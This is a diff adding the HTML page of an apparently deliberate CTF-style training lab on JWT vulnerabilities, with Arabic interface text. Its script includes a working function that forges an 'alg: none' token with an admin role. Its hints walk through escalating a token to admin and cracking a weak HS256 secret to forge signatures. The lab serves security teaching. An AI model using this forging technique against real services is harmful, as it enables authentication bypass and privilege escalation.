@@ -1,0 +1,335 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>CyberCorp Secure Identity Gateway | SEC-401 Lab 02</title>
+  <style>
+    :root {
+      --bg-dark: #0a0e17;
+      --card-bg: #111927;
+      --border-color: #1e293b;
+      --primary: #38bdf8;
+      --primary-hover: #0284c7;
+      --accent: #10b981;
+      --danger: #ef4444;
+      --warning: #f59e0b;
+      --text-main: #f8fafc;
+      --text-muted: #94a3b8;
+      --code-bg: #030712;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: var(--bg-dark);
+      color: var(--text-main);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Cairo", sans-serif;
+      line-height: 1.6;
+      padding: 24px 16px;
+    }
+    .container { max-width: 1000px; margin: 0 auto; }
+    header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding-bottom: 20px;
+      border-bottom: 1px solid var(--border-color);
+      margin-bottom: 24px;
+    }
+    .badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 4px 12px;
+      border-radius: 9999px;
+      font-size: 0.8rem;
+      font-weight: 600;
+      background: rgba(56, 189, 248, 0.1);
+      color: var(--primary);
+      border: 1px solid rgba(56, 189, 248, 0.2);
+    }
+    .badge.online {
+      background: rgba(16, 185, 129, 0.1);
+      color: var(--accent);
+      border-color: rgba(16, 185, 129, 0.3);
+    }
+    .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; }
+    @media (max-width: 768px) { .grid { grid-template-columns: 1fr; } }
+    .card {
+      background: var(--card-bg);
+      border: 1px solid var(--border-color);
+      border-radius: 12px;
+      padding: 20px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.4);
+    }
+    .card h2 {
+      font-size: 1.15rem;
+      color: var(--text-main);
+      margin-bottom: 12px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+    .input-group { margin-bottom: 14px; }
+    label { display: block; font-size: 0.85rem; color: var(--text-muted); margin-bottom: 6px; }
+    input, textarea {
+      width: 100%;
+      padding: 10px 14px;
+      background: var(--code-bg);
+      border: 1px solid var(--border-color);
+      border-radius: 8px;
+      color: #fff;
+      font-family: monospace;
+      font-size: 0.9rem;
+    }
+    input:focus, textarea:focus {
+      outline: none;
+      border-color: var(--primary);
+    }
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      padding: 10px 16px;
+      border-radius: 8px;
+      font-weight: 600;
+      font-size: 0.9rem;
+      cursor: pointer;
+      border: none;
+      transition: all 0.2s;
+    }
+    .btn-primary { background: var(--primary); color: #000; }
+    .btn-primary:hover { background: var(--primary-hover); }
+    .btn-secondary { background: #1e293b; color: #fff; border: 1px solid #334155; }
+    .btn-secondary:hover { background: #334155; }
+    .btn-danger { background: rgba(239, 68, 68, 0.2); color: var(--danger); border: 1px solid var(--danger); }
+    .btn-danger:hover { background: rgba(239, 68, 68, 0.3); }
+    .actions { display: flex; gap: 10px; flex-wrap: wrap; margin-top: 10px; }
+    .token-display {
+      background: var(--code-bg);
+      border: 1px solid var(--border-color);
+      border-radius: 8px;
+      padding: 12px;
+      font-family: monospace;
+      font-size: 0.85rem;
+      word-break: break-all;
+      max-height: 140px;
+      overflow-y: auto;
+      margin-top: 10px;
+    }
+    .token-header { color: #f43f5e; }
+    .token-payload { color: #a855f7; }
+    .token-signature { color: #06b6d4; }
+    .output-box {
+      background: var(--code-bg);
+      border: 1px solid #1e293b;
+      border-radius: 8px;
+      padding: 14px;
+      font-family: monospace;
+      font-size: 0.85rem;
+      min-height: 160px;
+      max-height: 350px;
+      overflow-y: auto;
+      white-space: pre-wrap;
+      color: #38bdf8;
+    }
+    .flag-banner {
+      background: rgba(16, 185, 129, 0.15);
+      border: 1px solid var(--accent);
+      color: #34d399;
+      padding: 16px;
+      border-radius: 8px;
+      font-weight: bold;
+      font-size: 1.1rem;
+      text-align: center;
+      margin-top: 15px;
+      font-family: monospace;
+      animation: pulse 2s infinite;
+    }
+    @keyframes pulse { 0% { opacity: 0.85; } 50% { opacity: 1; } 100% { opacity: 0.85; } }
+    .hints-card { margin-top: 20px; }
+    .hint-item {
+      padding: 10px 14px;
+      border-left: 3px solid var(--warning);
+      background: rgba(245, 158, 11, 0.05);
+      margin-bottom: 8px;
+      font-size: 0.85rem;
+      color: #cbd5e1;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <header>
+      <div>
+        <h1>CyberCorp Secure Identity Gateway</h1>
+        <p style="color: var(--text-muted); font-size: 0.9rem;">
+          VCTP SEC-401 — مختبر كسر آليات التوثيق والرموز المميزة (JWT Vulnerabilities)
+        </p>
+      </div>
+      <div>
+        <span class="badge online">● بوابة الهوية نشطة ومحمية بـ JWT</span>
+      </div>
+    </header>
+
+    <div class="grid">
+      <!-- Login & Token Generator -->
+      <div class="card">
+        <h2>🔑 تسجيل الدخول وتوليد الرمز المميز (JWT)</h2>
+        <div class="input-group">
+          <label>اسم المستخدم (Username):</label>
+          <input type="text" id="username" value="guest">
+        </div>
+        <div class="input-group">
+          <label>كلمة المرور (Password):</label>
+          <input type="password" id="password" value="guest123">
+        </div>
+        <div class="actions">
+          <button class="btn btn-primary" onclick="login()">تسجيل الدخول</button>
+          <button class="btn btn-secondary" onclick="quickFill('employee', 'employee123')">دخول كـ Employee</button>
+          <button class="btn btn-secondary" onclick="quickFill('guest', 'guest123')">دخول كـ Guest</button>
+        </div>
+
+        <div style="margin-top: 18px;">
+          <label>الرمز المميز النشط (Active Token):</label>
+          <textarea id="activeToken" rows="3" placeholder="سجل الدخول أو الصق رمز JWT هنا للتلاعب به..."></textarea>
+          <div class="actions">
+            <button class="btn btn-secondary" onclick="decodeToken()">فحص وتفكيك الرمز</button>
+            <button class="btn btn-secondary" onclick="craftNoneAlgorithmToken()">تطبيق ثغرة alg: none</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- Live Execution & Results -->
+      <div class="card">
+        <h2>⚡ لوحة الاختبار وفحص الصلاحيات</h2>
+        <p style="font-size: 0.85rem; color: var(--text-muted); margin-bottom: 12px;">
+          أرسل طلباتك للخدمات المحمية باستخدام الرمز المميز النشط:
+        </p>
+        <div class="actions" style="margin-bottom: 14px;">
+          <button class="btn btn-secondary" onclick="testEndpoint('/api/profile')">1. ملف المستخدم (/api/profile)</button>
+          <button class="btn btn-danger" onclick="testEndpoint('/api/admin/dashboard')">2. لوحة الإدارة (/api/admin/dashboard)</button>
+          <button class="btn btn-danger" onclick="testEndpoint('/api/admin/vault')">3. الخزنة الجذرية (/api/admin/vault)</button>
+        </div>
+
+        <label>سجل الاستجابة الفعلي (Response Output):</label>
+        <div id="output" class="output-box">// بانتظار إرسال الطلب عبر الطرفية أو المتصفح...</div>
+        <div id="flagContainer"></div>
+      </div>
+    </div>
+
+    <!-- Educational Hints -->
+    <div class="card hints-card">
+      <h2>🎯 إرشادات وخطوات الاستغلال العملي (Attack Methodology)</h2>
+      <div class="hint-item">
+        <strong>المرحلة 1 — كشف البنية:</strong> سجل الدخول كـ <code>guest</code>، ثم انسخ الرمز المميز وفككه. لاحظ الحقول الثلاثة: الرأس (Header) والحمولة (Payload) والتوقيع (Signature).
+      </div>
+      <div class="hint-item">
+        <strong>المرحلة 2 — ثغرة Algorithm: None (Flag 1):</strong> قم بتعديل الرأس إلى <code>{"alg":"none","typ":"JWT"}</code> والحمولة إلى <code>{"role":"admin","username":"admin"}</code> واحذف التوقيع النهائي، ثم اطلب <code>/api/admin/dashboard</code> للحصول على العلم الأول!
+      </div>
+      <div class="hint-item">
+        <strong>المرحلة 3 — كسر المفتاح السري HS256 (Flag 2):</strong> خادم <code>/api/admin/vault</code> يتطلب توقيعاً رقمياً حقيقياً. استخدم محطة Kali وأداة كسر التجزئة لاستخراج المفتاح السري الضعيف من الرمز الأصلي، ثم قم بتزوير توقيع صالح برتبة <code>admin</code>.
+      </div>
+    </div>
+  </div>
+
+  <script>
+    function quickFill(u, p) {
+      document.getElementById('username').value = u;
+      document.getElementById('password').value = p;
+      login();
+    }
+
+    async function login() {
+      const u = document.getElementById('username').value;
+      const p = document.getElementById('password').value;
+      const out = document.getElementById('output');
+      out.textContent = `[*] جاري المصادقة كـ ${u}...`;
+      try {
+        const res = await fetch('/api/login', {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({username: u, password: p})
+        });
+        const data = await res.json();
+        out.textContent = JSON.stringify(data, null, 2);
+        if (data.token) {
+          document.getElementById('activeToken').value = data.token;
+        }
+      } catch (err) {
+        out.textContent = `[!] خطأ في الاتصال: ${err.message}`;
+      }
+    }
+
+    function base64UrlEncode(str) {
+      return btoa(unescape(encodeURIComponent(str)))
+        .replace(/\+/g, '-')
+        .replace(/\//g, '_')
+        .replace(/=+$/, '');
+    }
+
+    function craftNoneAlgorithmToken() {
+      const token = document.getElementById('activeToken').value.trim();
+      const out = document.getElementById('output');
+      try {
+        let payload = {"sub": "admin", "username": "admin", "role": "admin", "iss": "CyberCorp-IDP"};
+        if (token && token.includes('.')) {
+          const parts = token.split('.');
+          const raw = decodeURIComponent(escape(atob(parts[1].replace(/-/g, '+').replace(/_/g, '/'))));
+          payload = JSON.parse(raw);
+          payload.role = "admin";
+          payload.username = "admin";
+        }
+        const header = {"alg": "none", "typ": "JWT"};
+        const forged = base64UrlEncode(JSON.stringify(header)) + "." + base64UrlEncode(JSON.stringify(payload)) + ".";
+        document.getElementById('activeToken').value = forged;
+        out.textContent = `[+] تم تزوير الرمز بنجاح بخوارزمية 'none' ورتبة 'admin':\n\n${forged}\n\nجرّب الآن الضغط على زر: '2. لوحة الإدارة (/api/admin/dashboard)'!`;
+      } catch (e) {
+        out.textContent = `[!] تعذر تزوير الرمز: ${e.message}`;
+      }
+    }
+
+    function decodeToken() {
+      const token = document.getElementById('activeToken').value.trim();
+      const out = document.getElementById('output');
+      if (!token || !token.includes('.')) {
+        out.textContent = "[!] الرجاء وضع رمز JWT صالح أولاً.";
+        return;
+      }
+      try {
+        const parts = token.split('.');
+        const h = atob(parts[0].replace(/-/g, '+').replace(/_/g, '/'));
+        const p = atob(parts[1].replace(/-/g, '+').replace(/_/g, '/'));
+        out.textContent = `[=== تفكيك الرمز المميز JWT ===]\n\n[1] HEADER:\n${JSON.stringify(JSON.parse(h), null, 2)}\n\n[2] PAYLOAD:\n${JSON.stringify(JSON.parse(p), null, 2)}\n\n[3] SIGNATURE:\n${parts[2] || "(فارغ / none)"}`;
+      } catch (e) {
+        out.textContent = `[!] خطأ أثناء فك التشفير: ${e.message}`;
+      }
+    }
+
+    async function testEndpoint(ep) {
+      const token = document.getElementById('activeToken').value.trim();
+      const out = document.getElementById('output');
+      const flagCont = document.getElementById('flagContainer');
+      flagCont.innerHTML = '';
+      out.textContent = `[*] جاري إرسال الطلب إلى: ${ep}...`;
+
+      try {
+        const res = await fetch(ep, {
+          headers: token ? {'Authorization': `Bearer ${token}`} : {}
+        });
+        const data = await res.json();
+        out.textContent = `HTTP ${res.status} ${res.statusText}\n\n` + JSON.stringify(data, null, 2);
+
+        if (data.flag1) {
+          flagCont.innerHTML = `<div class="flag-banner">🚩 العلم الأول مكتشف:<br><code>${data.flag1}</code></div>`;
+        }
+        if (data.flag2) {
+          flagCont.innerHTML = `<div class="flag-banner">🏆 علم الجذر الماستر مكتشف:<br><code>${data.flag2}</code></div>`;
+        }
+      } catch (err) {
+        out.textContent = `[!] خطأ في الاتصال: ${err.message}`;
+      }
+    }
+  </script>
+</body>
+</html>
